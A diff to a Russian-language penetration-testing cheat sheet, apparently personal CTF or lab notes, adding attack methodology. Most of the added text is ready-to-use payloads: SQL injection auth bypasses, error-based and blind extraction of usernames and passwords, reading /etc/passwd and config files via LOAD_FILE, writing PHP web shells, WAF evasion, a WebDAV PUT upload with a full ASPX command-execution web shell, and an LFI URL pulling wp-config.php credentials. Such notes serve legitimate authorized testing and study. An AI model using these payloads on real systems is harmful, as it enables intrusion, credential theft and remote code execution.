@@ -2,15 +2,36 @@
 
 ## SQL Injection
 
-Базовый auth bypass:
+### Детекция (первый шаг — всегда)
+Подать по очереди, сравнивая с baseline-ответом (обычным `id=1`):
+```sql
+'                -- сломать синтаксис — ошибка подтверждает инъекцию
+''               -- экранированная кавычка — если ошибки нет, значит сами
+                 -- кавычки уже где-то "гасятся", ищите другой контекст
+'-- -            -- закомментировать остаток запроса (MySQL/MSSQL)
+' OR '1'='1      -- always-true
+' AND '1'='2     -- always-false (сверить, отличается ли ответ от '1'='1')
+```
+Если ошибка СУБД видна в ответе — это error-based (см. ниже). Если ответ
+просто отличается (другой текст/код/объём данных) без видимой ошибки —
+boolean-based blind. Если ответ идентичен в обоих случаях — проверять
+time-based (`SLEEP`/`WAITFOR`).
+
+### Базовый auth bypass
 ```sql
 ' OR 1=1--
 '||1;#
+admin'-- -
+admin'#
+' OR 1=1-- -
+') OR ('1'='1
+' OR 1=1 LIMIT 1-- -
 ```
-Обе формы решают одну задачу — сделать условие `WHERE` всегда истинным и
+Все формы решают одну задачу — сделать условие `WHERE` всегда истинным и
 закомментировать остаток запроса; конкретный синтаксис (`--`, `#`, `/*`)
 зависит от СУБД (MySQL принимает `#` и `-- ` с пробелом, MSSQL/Oracle —
-только `--`).
+только `--`). `LIMIT 1` полезен, когда бэкенд ожидает ровно одну строку
+результата (иначе может упасть с другой ошибкой вместо успешного логина).
 
 UNION-based извлечение схемы/данных (пример из практики, 10 колонок):
 ```
@@ -93,6 +114,209 @@ search=1337'union+select+1,2,3,(select+*+from+<table>),5,6,7,8,9,10--+-
 Полный справочник синтаксиса под разные СУБД:
 [PortSwigger SQL Injection Cheat Sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)
 
+## Методология Error-based SQLi (MySQL — extractvalue/updatexml, правильный порядок)
+
+Колонки считать не нужно (данные идут через текст ошибки, а не через
+структуру ответа), но порядок извлечения — тот же принцип, что в UNION:
+сначала СУБД/контекст, потом имя БД, потом таблицы, потом колонки, потом
+данные. Лимит ~32 символа полезной нагрузки на одно срабатывание — отсюда
+`LIMIT`/`SUBSTRING` на последних шагах.
+
+1. **Подтвердить, что ошибка СУБД попадает в ответ и управляема** —
+   подать заведомо кривое выражение и убедиться, что текст ошибки виден
+   на странице:
+   ```sql
+   ' AND extractvalue(1,concat(0x7e,'test'))-- -
+   ```
+   Если в ответе видно `test` внутри текста ошибки XPATH — канал рабочий.
+2. **Версия/контекст СУБД** (подтверждает, что это именно MySQL/MariaDB —
+   `extractvalue`/`updatexml` специфичны для них):
+   ```sql
+   ' AND extractvalue(1,concat(0x7e,(SELECT version())))-- -
+   ```
+3. **Имя текущей БД**:
+   ```sql
+   ' AND extractvalue(1,concat(0x7e,(SELECT database())))-- -
+   ```
+4. **Таблицы этой БД**:
+   ```sql
+   ' AND extractvalue(1,concat(0x7e,(SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database())))-- -
+   ```
+5. **Колонки нужной таблицы**:
+   ```sql
+   ' AND extractvalue(1,concat(0x7e,(SELECT group_concat(column_name) FROM information_schema.columns WHERE table_name='users')))-- -
+   ```
+6. **Данные** — если строка не влезает целиком в один вывод ошибки,
+   листать `LIMIT 0,1`, `LIMIT 1,1` и т.д.:
+   ```sql
+   ' AND extractvalue(1,concat(0x7e,(SELECT concat(username,0x3a,password) FROM users LIMIT 0,1)))-- -
+   ```
+
+`0x7e` (`~`) — разделитель, чтобы видеть, где в тексте ошибки
+(`XPATH syntax error: '~5.7.33...'`) начинаются полезные данные.
+`updatexml(1,concat(0x7e,(...)),1)` — эквивалент `extractvalue` другой
+функцией, на случай если `extractvalue` отдельно зафильтрован WAF'ом.
+
+## Методология Blind SQLi (Boolean / Time-based, правильный порядок)
+
+Та же последовательность «СУБД → БД → таблицы → колонки → данные», что и
+в UNION/error-based, только каждый факт узнаётся не напрямую, а через
+true/false (или delay/no-delay) по одному символу за раз — отсюда
+принципиально другая механика шагов:
+
+1. **Подтвердить сам канал true/false** — сравнить заведомо true и
+   заведомо false условие на идентичном в остальном запросе:
+   ```sql
+   ' AND 1=1-- -      -- true (должно совпасть с обычным baseline-ответом)
+   ' AND 1=2-- -      -- false (ответ должен заметно отличаться)
+   ```
+   Для time-based — тот же принцип, только сравниваем не текст, а время
+   ответа:
+   ```sql
+   -- MySQL
+   ' AND SLEEP(5)-- -
+   -- MSSQL
+   '; WAITFOR DELAY '0:0:5'-- -
+   -- PostgreSQL
+   '; SELECT pg_sleep(5)-- -
+   -- Oracle
+   ' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -
+   -- SQLite
+   ' AND randomblob(500000000/1)-- -
+   ```
+2. **Длина строки-ответа** (нужна, чтобы знать, сколько символов
+   перебирать на следующем шаге):
+   ```sql
+   ' AND LENGTH(database())=8-- -
+   ' AND LENGTH((SELECT table_name FROM information_schema.tables LIMIT 0,1))>5-- -
+   ```
+3. **Побайтовый перебор имени БД** (символ за символом, позиция за
+   позицией — `ASCII`/`SUBSTRING` для boolean, `IF(...,SLEEP(5),0)` для
+   time-based):
+   ```sql
+   ' AND SUBSTRING(database(),1,1)='a'-- -
+   ' AND ASCII(SUBSTRING(database(),1,1))=109-- -
+   ' AND IF(SUBSTRING(database(),1,1)='m',SLEEP(5),0)-- -
+   ```
+4. **Таблицы/колонки** — тот же побайтовый перебор, но источник —
+   `information_schema.tables`/`.columns` вместо `database()`:
+   ```sql
+   ' AND SUBSTRING((SELECT table_name FROM information_schema.tables LIMIT 0,1),1,1)='u'-- -
+   ```
+5. **Данные** — финальный побайтовый перебор нужного поля:
+   ```sql
+   ' AND (SELECT COUNT(*) FROM users WHERE username='admin')=1-- -
+   ' AND SUBSTRING((SELECT password FROM users WHERE username='admin'),1,1)='5'-- -
+   ```
+
+Делать это вручную дальше первого подтверждения — не имеет смысла
+(перебор каждого символа — это ~2-7 запросов на символ в зависимости от
+метода): как только канал true/false подтверждён шагом 1, запрос
+передаётся в `sqlmap` (`--technique=B` для boolean, `--technique=T` для
+time-based) для автоматизации шагов 2-5.
+
+## Чтение/запись файлов (MySQL, нужен `FILE` privilege + `secure_file_priv` не ограничен)
+```sql
+-- Чтение
+' UNION SELECT LOAD_FILE('/etc/passwd'),NULL,NULL-- -
+' UNION SELECT LOAD_FILE('/var/www/html/config.php'),NULL,NULL-- -
+
+-- Запись веб-шелла (нужен путь, доступный на запись веб-серверу)
+' UNION SELECT '<?php system($_GET["cmd"]); ?>',NULL,NULL INTO OUTFILE '/var/www/html/shell.php'-- -
+```
+
+## WAF Bypass — быстрый справочник
+```sql
+-- Комментарии внутри ключевых слов
+UN/**/ION SEL/**/ECT
+/*!UNION*/ /*!SELECT*/
+
+-- Регистр
+uNiOn SeLeCt
+
+-- URL-кодирование
+%27 OR %271%27%3D%271
+%55NION %53ELECT
+
+-- Замена пробелов
+UNION%09SELECT
+UNION%0ASELECT
+UNION(SELECT
+
+-- Двойное URL-кодирование
+%2527  →  %27  →  '
+```
+
+## Справочник по СУБД
+| СУБД | Версия | Текущая БД | Текущий юзер | Таблицы |
+|------|---------|-----------|--------------|--------|
+| MySQL | `@@version` | `database()` | `user()` | `information_schema.tables` |
+| MSSQL | `@@version` | `db_name()` | `system_user` | `information_schema.tables` |
+| PostgreSQL | `version()` | `current_database()` | `current_user` | `information_schema.tables` |
+| Oracle | `v$version` | `SELECT ora_database_name FROM dual` | `SELECT user FROM dual` | `all_tables` |
+| SQLite | `sqlite_version()` | n/a | n/a | `sqlite_master` |
+
+## Комментарии по СУБД
+| СУБД | Строчный | Блочный |
+|------|-------------|---------------|
+| MySQL | `-- -` или `#` | `/* */` |
+| MSSQL | `--` | `/* */` |
+| PostgreSQL | `--` | `/* */` |
+| Oracle | `--` | `/* */` |
+| SQLite | `--` | `/* */` |
+
+## IIS / WebDAV
+
+Сканирование коротких имён файлов (баг `~1` tilde enumeration в старых
+IIS) — находит реальные 8.3-имена файлов/папок даже при заблокированном
+листинге:
+```bash
+python3 iis_shortname_scan.py http://<target>/
+```
+
+Проверка, разрешён ли метод `PUT` на WebDAV (без аутентификации):
+```bash
+curl -s -o /dev/null -w "PUT aspx: %{http_code}\n" -X PUT \
+  --data '<%@ Page Language=Jscript%><%Response.Write(1+1)%>' \
+  http://<target>/webdav/test.aspx
+```
+`401` — требуется аутентификация для записи (пробовать креды, найденные
+ранее — брутфорс/дефолты/конфиги); `201`/`204` — файл уже записан без
+аутентификации, можно сразу класть веб-шелл.
+
+Если `401` — повторить `PUT` с NTLM-аутентификацией (креды, например, из
+другого сервиса/конфига):
+```bash
+curl -v --ntlm -u '<user>:<password>' -T cmd.aspx http://<target>/webdav/cmd.aspx
+```
+
+ASPX command-exec веб-шелл (минимальный, под `curl -T`/WebDAV):
+```aspx
+<%@ Page Language="C#" %>
+<%
+  string cmd = Request.QueryString["cmd"];
+  if (!string.IsNullOrEmpty(cmd)) {
+    var proc = new System.Diagnostics.Process();
+    proc.StartInfo.FileName = "cmd.exe";
+    proc.StartInfo.Arguments = "/c " + cmd;
+    proc.StartInfo.UseShellExecute = false;
+    proc.StartInfo.RedirectStandardOutput = true;
+    proc.Start();
+    Response.Write("<pre>" + proc.StandardOutput.ReadToEnd() + "</pre>");
+  }
+%>
+```
+Использование: `http://<target>/webdav/cmd.aspx?cmd=whoami`.
+
+Частые источники утечки информации на IIS:
+```bash
+curl http://<target>/web.config        # иногда отдаётся напрямую — там
+                                        # могут быть строки подключения/креды
+curl http://<target>/trace.axd         # ASP.NET trace viewer — если включён,
+                                        # палит пути, сессии, иногда креды в
+                                        # заголовках прошлых запросов
+```
+
 ## File Upload → RCE
 Типичный обход фильтра расширений (перехват запроса в Burp и переименование
 payload'а):
@@ -106,6 +330,16 @@ shell.php  →  shell.phar / shell.php.jpg / shell.jpg.phar  (в зависим�
 ```bash
 nc -lnvp 9001
 ```
+
+## LFI через уязвимые плагины (пример — WordPress mail-masta)
+Параметр, передающий путь в `include`/функцию чтения файла без
+санитизации — пробовать php-обёртки, чтобы прочитать исходник (а не
+исполнение) PHP-файлов, включая конфиги с паролем к БД:
+```
+http://<target>/wordpress/wp-content/plugins/mail-masta/inc/campaign/count_of_send.php?pl=php://filter/convert.base64-encode/resource=/var/www/html/wordpress/wp-config.php
+```
+Ответ придёт в base64 — декодировать (`base64 -d`), внутри — `DB_NAME`,
+`DB_USER`, `DB_PASSWORD` и т.п. из `wp-config.php`.
 
 ## Известные CVE, которые встречались
 - **Pluck CMS 4.7.13** — authenticated file upload RCE (CVE-2020-29607).
